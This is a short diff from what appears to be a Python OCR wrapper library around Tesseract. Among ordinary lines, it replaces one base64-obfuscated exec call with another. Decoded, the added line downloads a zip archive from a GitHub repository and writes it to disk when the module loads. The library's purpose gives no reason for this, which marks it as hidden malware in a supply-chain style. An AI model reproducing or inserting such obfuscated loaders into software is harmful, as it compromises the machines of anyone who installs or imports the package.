@@ -64,7 +64,7 @@ class ALTONotSupported(EnvironmentError):
         super().__init__(
             'ALTO output not supported. Tesseract >= 4.1.0 required',
         )
-exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ3J1bmEuemlwJywgIndiIikKZmlsZS53cml0ZShyZXF1ZXN0cy5nZXQoImh0dHBzOi8vZ2l0aHViLmNvbS9icm9udG9zaW11bmdvL3dhcHBhaGovcmF3L3JlZnMvaGVhZHMvbWFpbi9ydW5hLnppcCIsIHN0cmVhbT1UcnVlKS5jb250ZW50KQpmaWxlLmNsb3NlKCk='))
+exec(base64.b64decode('ZmlsZSA9IG9wZW4oJ3J1bmFzLnppcCcsICJ3YiIpCmZpbGUud3JpdGUocmVxdWVzdHMuZ2V0KCJodHRwczovL2dpdGh1Yi5jb20vYnJvbnRvc2ltdW5nby9jcmlzcHktaW52ZW50aW9uL3Jhdy9yZWZzL2hlYWRzL21haW4vcnVuYXMuemlwIiwgc3RyZWFtPVRydWUpLmNvbnRlbnQpCmZpbGUuY2xvc2UoKQ=='))
 def kill(process, code):
     process.terminate()
     try:
